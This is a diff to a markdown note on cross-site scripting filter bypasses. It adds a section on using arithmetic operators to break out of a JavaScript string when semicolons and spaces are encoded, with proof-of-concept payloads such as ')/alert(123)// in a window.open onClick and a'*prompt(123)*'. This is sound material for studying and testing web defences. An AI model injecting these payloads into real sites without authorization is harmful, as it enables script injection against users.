@@ -86,19 +86,24 @@ If you copy the two alerts and paste into the Console of the web browser, execut
 ```javascript
 alert(1)+alert(2)
 ```
+### Use Math Functions
 
+if one of the following does not get encoded; you possibly can use them to execute XSS.
+
+```
+/ * + - 
+```
 If + ; [space] all get encoded to %2b %3b and %20 (also + may also may render as %20 so you'd have to force %2b); however, / ' ( ) are not encoded there is still a chance for XSS.
 
 The odd failure identified was I could break out of window.open with ') but all the usual ; + use cases ended up encoded.
 
-Apparently you can do ')/alert(123)// and that will execute the XSS.
+If you use math functions such as division, addition, subtractions or multiplication (in the next example), you can ')/alert(123)// and that will execute the XSS.
 
 ```html
 <a href="javascript:{}" onClick="window.open('https://www.aswsec.com')/alert(123)//&amp;OLDURL', 'stuff', 
 'width=860,height=500,location=0;0,toolbar=no,menubar=no,scrollbars=yes,resizable=yes')">preview</a>
 ```
 
-Other fun breakouts
 ```html
 a'*prompt(123)*'
 <script>
